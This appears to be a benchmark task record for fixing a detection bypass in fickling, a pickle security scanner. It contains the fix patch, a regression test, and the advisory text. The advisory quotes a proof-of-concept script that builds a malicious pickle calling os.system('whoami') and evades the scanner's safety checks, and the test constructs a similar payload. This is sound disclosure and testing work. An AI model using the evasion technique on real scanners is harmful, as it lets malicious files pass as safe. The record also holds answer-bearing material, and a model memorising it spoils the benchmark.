@@ -1,0 +1,199 @@
+{
+  "id": "GHSA-h4rm-mm56-xf63",
+  "aliases": [
+    "CVE-2026-22612",
+    "PYSEC-2026-1370"
+  ],
+  "cwes": [
+    "CWE-502"
+  ],
+  "severity": "HIGH",
+  "package": "fickling",
+  "repo": {
+    "owner": "trailofbits",
+    "name": "fickling",
+    "url": "https://github.com/trailofbits/fickling"
+  },
+  "base_commit": "e08346b7171329a34aa817848e98cd9a10024a78",
+  "fix_commit": "9f309ab834797f280cb5143a2f6f987579fa7cdf",
+  "python_requires": ">=3.9",
+  "changed_source_files": [
+    "fickling/fickle.py"
+  ],
+  "changed_test_files": [
+    "test/test_bypasses.py",
+    "test/test_pickle.py"
+  ],
+  "source_patch": "diff --git a/fickling/fickle.py b/fickling/fickle.py\nindex d87c380..6f6499d 100644\n--- a/fickling/fickle.py\n+++ b/fickling/fickle.py\n@@ -1110,12 +1110,8 @@ class Global(Opcode):\n \n     def run(self, interpreter: Interpreter):\n         module, attr = self.module, self.attr\n-        if module in (\"__builtin__\", \"__builtins__\", \"builtins\"):\n-            # no need to emit an import for builtins!\n-            pass\n-        else:\n-            alias = ast.alias(attr)\n-            interpreter.module_body.append(ast.ImportFrom(module=module, names=[alias], level=0))\n+        alias = ast.alias(attr)\n+        interpreter.module_body.append(ast.ImportFrom(module=module, names=[alias], level=0))\n         interpreter.stack.append(ast.Name(attr, ast.Load()))\n \n     def encode(self) -> bytes:\n@@ -1166,13 +1162,8 @@ class StackGlobal(NoOp):\n                 f\"Module: {module!r}, Attr: {attr!r}\"\n             )\n \n-        # Continue with normal processing\n-        if module in (\"__builtin__\", \"__builtins__\", \"builtins\"):\n-            # no need to emit an import for builtins!\n-            pass\n-        else:\n-            alias = ast.alias(attr)\n-            interpreter.module_body.append(ast.ImportFrom(module=module, names=[alias], level=0))\n+        alias = ast.alias(attr)\n+        interpreter.module_body.append(ast.ImportFrom(module=module, names=[alias], level=0))\n         interpreter.stack.append(ast.Name(attr, ast.Load()))\n \n \n@@ -1194,12 +1185,8 @@ class Inst(StackSliceOpcode):\n \n     def run(self, interpreter: Interpreter, stack_slice: List[ast.expr]):\n         module, classname = self.module, self.cls\n-        if module in (\"__builtin__\", \"__builtins__\", \"builtins\"):\n-            # no need to emit an import for builtins!\n-            pass\n-        else:\n-            alias = ast.alias(classname)\n-            interpreter.module_body.append(ast.ImportFrom(module=module, names=[alias], level=0))\n+        alias = ast.alias(classname)\n+        interpreter.module_body.append(ast.ImportFrom(module=module, names=[alias], level=0))\n         args = ast.Tuple(tuple(stack_slice))\n         call = ast.Call(ast.Name(classname, ast.Load()), list(args.elts), [])\n         var_name = interpreter.new_variable(call)\n",
+  "test_patch": "diff --git a/test/test_bypasses.py b/test/test_bypasses.py\nindex d323aa6..f92b4c0 100644\n--- a/test/test_bypasses.py\n+++ b/test/test_bypasses.py\n@@ -345,3 +345,34 @@ class TestBypasses(TestCase):\n             res.detailed_results()[\"AnalysisResult\"].get(\"UnsafeImports\"),\n             \"from multiprocessing.util import spawnv_passfds\",\n         )\n+\n+    # https://github.com/trailofbits/fickling/security/advisories/GHSA-h4rm-mm56-xf63\n+    def test_builtins_import_bypass(self):\n+        pickled = Pickled(\n+            [\n+                op.Global(\"builtins __import__\"),\n+                op.String(\"os\"),\n+                op.TupleOne(),\n+                op.Reduce(),\n+                op.Put(0),\n+                op.Pop(),\n+                op.Global(\"builtins getattr\"),\n+                op.Get(0),\n+                op.String(\"system\"),\n+                op.TupleTwo(),\n+                op.Reduce(),\n+                op.Put(1),\n+                op.Pop(),\n+                op.Get(1),\n+                op.String(\"whoami\"),\n+                op.TupleOne(),\n+                op.Reduce(),\n+                op.Stop(),\n+            ]\n+        )\n+        res = check_safety(pickled)\n+        self.assertGreater(res.severity, Severity.LIKELY_SAFE)\n+        self.assertEqual(\n+            res.detailed_results()[\"AnalysisResult\"].get(\"UnsafeImports\"),\n+            \"from builtins import getattr\",\n+        )\ndiff --git a/test/test_pickle.py b/test/test_pickle.py\nindex e71785a..beaefb4 100644\n--- a/test/test_pickle.py\n+++ b/test/test_pickle.py\n@@ -87,7 +87,7 @@ class TestInterpreter(TestCase):\n     def test_call(self):\n         pickled = Pickled(\n             [\n-                fpickle.Global.create(\"__builtins__\", \"eval\"),\n+                fpickle.Global.create(\"builtins\", \"eval\"),\n                 fpickle.Mark(),\n                 fpickle.Unicode(\"(lambda:1234)()\"),\n                 fpickle.Tuple(),\n@@ -102,7 +102,7 @@ class TestInterpreter(TestCase):\n             [\n                 fpickle.Mark(),\n                 fpickle.Unicode(\"1234\"),\n-                fpickle.Inst.create(\"__builtins__\", \"int\"),\n+                fpickle.Inst.create(\"builtins\", \"int\"),\n                 fpickle.Stop(),\n             ]\n         )\n",
+  "summary": "Fickling vulnerable to detection bypass due to \"builtins\" blindness",
+  "era": "post_cutoff",
+  "verified": true,
+  "instruction": "The package `fickling` has a security vulnerability (CWE-502). A regression test describing the required secure behaviour has been added to the repository. Modify the package source so the test passes while keeping existing behaviour intact. Do not edit tests.",
+  "f2p_tests": [
+    "test.test_bypasses.TestBypasses::test_builtins_import_bypass"
+  ],
+  "p2p_tests": [
+    "test.test_bypasses.TestBypasses::test_missing_code",
+    "test.test_bypasses.TestBypasses::test_missing_cprofile",
+    "test.test_bypasses.TestBypasses::test_missing_ctypes",
+    "test.test_bypasses.TestBypasses::test_missing_importlib",
+    "test.test_bypasses.TestBypasses::test_missing_marshal_and_types",
+    "test.test_bypasses.TestBypasses::test_missing_multiprocessing",
+    "test.test_bypasses.TestBypasses::test_missing_pty_unsafe_imports_ghsa",
+    "test.test_bypasses.TestBypasses::test_missing_pty_unsafe_imports_pr",
+    "test.test_bypasses.TestBypasses::test_missing_pydoc",
+    "test.test_bypasses.TestBypasses::test_missing_runpy",
+    "test.test_pickle.TestInterpreter::test_bytes",
+    "test.test_pickle.TestInterpreter::test_call",
+    "test.test_pickle.TestInterpreter::test_dicts",
+    "test.test_pickle.TestInterpreter::test_dumps",
+    "test.test_pickle.TestInterpreter::test_duplicate_proto",
+    "test.test_pickle.TestInterpreter::test_insert",
+    "test.test_pickle.TestInterpreter::test_insert_list_arg",
+    "test.test_pickle.TestInterpreter::test_insert_run_last",
+    "test.test_pickle.TestInterpreter::test_insert_run_last_replace_output",
+    "test.test_pickle.TestInterpreter::test_insert_stacked",
+    "test.test_pickle.TestInterpreter::test_inst",
+    "test.test_pickle.TestInterpreter::test_int",
+    "test.test_pickle.TestInterpreter::test_lists",
+    "test.test_pickle.TestInterpreter::test_stacked_pickles",
+    "test.test_pickle.TestInterpreter::test_strings",
+    "test.test_pickle.TestInterpreter::test_tuples",
+    "test.test_pickle.TestInterpreter::test_unused_variables"
+  ],
+  "test_files": [
+    "test/test_bypasses.py",
+    "test/test_pickle.py"
+  ],
+  "python": "3.9",
+  "n_before_pass": 27,
+  "n_after_pass": 28,
+  "stability": {
+    "runs": 3,
+    "f2p_dropped": 0,
+    "p2p_dropped": 0
+  },
+  "pip_freeze": [
+    "backports.asyncio.runner==1.2.0",
+    "certifi==2026.10.23",
+    "charset-normalizer==3.5.2",
+    "exceptiongroup==1.3.1",
+    "freezegun==1.5.5",
+    "idna==3.20",
+    "iniconfig==2.1.0",
+    "mock==5.2.0",
+    "nose==1.3.7",
+    "packaging==26.3",
+    "pip==23.0.1",
+    "pluggy==1.6.0",
+    "Pygments==2.21.0",
+    "pytest==8.4.2",
+    "pytest-asyncio==1.2.0",
+    "pytest-mock==3.15.1",
+    "python-dateutil==3.0.0",
+    "PyYAML==6.0.3",
+    "requests==2.32.5",
+    "requests-mock==1.12.1",
+    "responses==0.26.3",
+    "setuptools==79.0.1",
+    "six==1.17.0",
+    "stdlib-list==0.11.1",
+    "tomli==2.5.0",
+    "typing_extensions==4.16.0",
+    "tzdata==2026.6",
+    "urllib3==2.6.3",
+    "wheel==0.45.1"
+  ],
+  "reference": {
+    "schema": 1,
+    "advisory": {
+      "id": "GHSA-h4rm-mm56-xf63",
+      "summary": "Fickling vulnerable to detection bypass due to \"builtins\" blindness",
+      "details": "#Fickling's assessment\n\nFickling started emitting AST nodes for builtins imports in order to match them during analysis (https://github.com/trailofbits/fickling/commit/9f309ab834797f280cb5143a2f6f987579fa7cdf). \n\n# Original report\n\n### Summary\nFickling works by\nPickle bytecode --> AST --> Security analysis\nHowever while going from bytecode to AST, some import nodes are removed which blinds the security analysis\n\nfickling/fickling/fickle.py\n```python\n    def run(self, interpreter: Interpreter):\n        module, attr = self.module, self.attr\n        if module in (\"__builtin__\", \"__builtins__\", \"builtins\"):\n            # no need to emit an import for builtins!\n            pass\n        else:\n            alias = ast.alias(attr)\n            interpreter.module_body.append(ast.ImportFrom(module=module, names=[alias], level=0))\n        interpreter.stack.append(ast.Name(attr, ast.Load()))\n\n    def encode(self) -> bytes:\n        return f\"c{self.module}\\n{self.attr}\\n\".encode()\n```\nHere we see that no import nodes are emitted for builtins\nHowever builtins is marked as an unsafe import\n\nfickling/fickling/analysis.py\n```python\nUNSAFE_MODULES = {\n        \"__builtin__\": \"This module contains dangerous functions that can execute arbitrary code.\",\n        \"__builtins__\": \"This module contains dangerous functions that can execute arbitrary code.\",\n        \"builtins\": \"This module contains dangerous functions that can execute arbitrary code.\",\n```\n\nBut because there are no import nodes for builtins (they werent emitted when making the AST), the security scanner is effectively blind.\n\nThis can allow for security bypasses like this\n\npoc.py (script to create payload)\n```python\nimport os\n\nGLOBAL = b'c'    # Import module.name\nSTRING = b'S'    # Push string\nTUPLE1 = b'\\x85' # Build tuple of 1\nTUPLE2 = b'\\x86' # Build tuple of 2\nEMPTY_TUPLE = b')'\nREDUCE = b'R'    # Call function\nPUT    = b'p'    # Memoize (Variable assignment)\nGET    = b'g'    # Load from memo (Variable usage)\nPOP    = b'0'    # Discard top of stack\nEMPTY_DICT = b'}'\nSETITEM = b's'   # Add key/value to dict\nBUILD  = b'b'    # Update object state (Liveness satisfy)\nSTOP   = b'.'    # Finish and return stack top\n\ndef generate_raw_payload():\n    payload = b\"\"\n\n    payload += GLOBAL + b\"builtins\\n__import__\\n\"\n    payload += STRING + b\"'os'\\n\"\n    payload += TUPLE1 + REDUCE\n    payload += PUT + b\"0\\n\" # _var0 = os module\n    payload += POP\n\n    payload += GLOBAL + b\"builtins\\ngetattr\\n\"\n    payload += GET + b\"0\\n\" # os module\n    payload += STRING + b\"'system'\\n\"\n    payload += TUPLE2 + REDUCE\n    payload += PUT + b\"1\\n\" # _var1 = os.system\n    payload += POP\n\n    payload += GET + b\"1\\n\" # os.system\n    payload += STRING + b\"'whoami'\\n\" # COMMAND\n    payload += TUPLE1 + REDUCE\n    payload += PUT + b\"2\\n\" \n    payload += POP\n\n    payload += GLOBAL + b\"builtins\\nException\\n\"\n    payload += EMPTY_TUPLE + REDUCE\n    payload += PUT + b\"3\\n\"\n    \n    payload += EMPTY_DICT\n    payload += STRING + b\"'rce_status'\\n\"\n    payload += GET + b\"2\\n\" \n    payload += SETITEM  \n    \n    payload += BUILD\n    \n    payload += STOP\n\n    return payload\n\nif __name__ == \"__main__\":\n    data = generate_raw_payload()\n    with open(\"raw_bypass.pkl\", \"wb\") as f:\n        f.write(data)\n    \n    print(\"Generated 'raw_bypass.pkl'\")\n```\n\nThis creates a pickle file which imports the OS module using __import__ which is a part of builtins. if the security scanner wasnt blinded it would have been flagged immidiately.\n\nHowever now fickling sees the pickle payload as\n\n```python\n_var0 = __import__('os')\n_var1 = getattr(_var0, 'system')\n_var2 = _var1('whoami')\n_var3 = Exception()\n_var4 = _var3\n_var4.__setstate__({'rce_status': _var2})\nresult0 = _var4\n```\n\n<img width=\"810\" height=\"182\" alt=\"image\" src=\"https://github.com/user-attachments/assets/5bfe8c34-7bc0-429f-83ce-d0c2f1928aca\" />\n\n\nAs you can see there is no mention of builtins anywhere so it isnt flagged\n\nAdditionally, the payload builder uses a technique to ensure that no variable get flagged as \"UNUSED\"\nWe deceive the data flow analysis heuristic by using the BUILD opcode to update an objects internal state. \nBy taking the result of os.system (the exit code) and using it as a value in a dictionary that is then \"built\" into a returned exception object, we create a logical dependency chain.\n\nThe end result is that the malicious pickle gets classified as LIKELY_SAFE\n\nFixes: \nEnsure that import objects are emitted for imports from builtins depending on what those imports are, say emit import nodes for dangerous functions like ```__import__``` while not emitting for stuff like ```dict()```",
+      "aliases": [
+        "CVE-2026-22612",
+        "PYSEC-2026-1370"
+      ],
+      "published": "2026-01-09T22:29:02Z",
+      "modified": "2026-07-07T17:57:34.960342219Z",
+      "severity": "HIGH",
+      "cwe_ids": [
+        "CWE-502"
+      ],
+      "affected": [
+        {
+          "package": "fickling",
+          "ranges": [
+            {
+              "type": "ECOSYSTEM",
+              "events": [
+                {
+                  "introduced": "0"
+                },
+                {
+                  "fixed": "0.1.7"
+                }
+              ]
+            }
+          ]
+        }
+      ],
+      "references": [
+        {
+          "type": "WEB",
+          "url": "https://github.com/trailofbits/fickling/security/advisories/GHSA-h4rm-mm56-xf63"
+        },
+        {
+          "type": "ADVISORY",
+          "url": "https://nvd.nist.gov/vuln/detail/CVE-2026-22612"
+        },
+        {
+          "type": "WEB",
+          "url": "https://github.com/trailofbits/fickling/pull/195"
+        },
+        {
+          "type": "WEB",
+          "url": "https://github.com/trailofbits/fickling/commit/9f309ab834797f280cb5143a2f6f987579fa7cdf"
+        },
+        {
+          "type": "PACKAGE",
+          "url": "https://github.com/trailofbits/fickling"
+        },
+        {
+          "type": "WEB",
+          "url": "https://github.com/trailofbits/fickling/blob/977b0769c13537cd96549c12bb537f05464cf09c/test/test_bypasses.py#L349"
+        },
+        {
+          "type": "WEB",
+          "url": "https://github.com/trailofbits/fickling/releases/tag/v0.1.7"
+        }
+      ],
+      "source": "https://api.osv.dev/v1/vulns/GHSA-h4rm-mm56-xf63",
+      "related_advisories": [],
+      "status": "ok"
+    },
+    "fix_commit": {
+      "status": "ok",
+      "sha": "9f309ab834797f280cb5143a2f6f987579fa7cdf",
+      "authored_at": "2026-01-09T10:50:55+01:00",
+      "committed_at": "2026-01-09T18:42:19+01:00",
+      "message": "Emit AST nodes for builtins imports\n\nSee GHSA-h4rm-mm56-xf63.",
+      "url": "https://github.com/trailofbits/fickling/commit/9f309ab834797f280cb5143a2f6f987579fa7cdf"
+    },
+    "pull_requests": [
+      {
+        "status": "ok",
+        "number": 195,
+        "url": "https://github.com/trailofbits/fickling/pull/195",
+        "title": "Address recent security reports",
+        "body": "This fixes [GHSA-wfq2-52f7-7qvj](https://github.com/trailofbits/fickling/security/advisories/GHSA-wfq2-52f7-7qvj), [GHSA-q5qq-mvfm-j35x](https://github.com/trailofbits/fickling/security/advisories/GHSA-q5qq-mvfm-j35x), [GHSA-p523-jq9w-64x9](https://github.com/trailofbits/fickling/security/advisories/GHSA-p523-jq9w-64x9), [GHSA-5hvc-6wx8-mvv4](https://github.com/trailofbits/fickling/security/advisories/GHSA-5hvc-6wx8-mvv4), [GHSA-h4rm-mm56-xf63](https://github.com/trailofbits/fickling/security/advisories/GHSA-h4rm-mm56-xf63). \r\n\r\nThe changes are mostly additions to the list of unsafe imports, with the exception of [GHSA-h4rm-mm56-xf63](https://github.com/trailofbits/fickling/security/advisories/GHSA-h4rm-mm56-xf63) that required emitting AST nodes for builtins imports, and [GHSA-q5qq-mvfm-j35x](https://github.com/trailofbits/fickling/security/advisories/GHSA-q5qq-mvfm-j35x) for which we now extract top-level package names instead of comparing the full import name to the blocklist of unsafe imports.",
+        "merged_at": "2026-01-09T17:42:20Z",
+        "merge_commit_sha": "0a908edb764b2febcc1ff52545a5d56e53a1a215"
+      }
+    ],
+    "pull_requests_status": "ok",
+    "enriched_at": "2026-11-13T14:39:31+00:00",
+    "note": "Human-written context from OSV and the project's git history. Answer-bearing: never include in model prompts."
+  }
+}
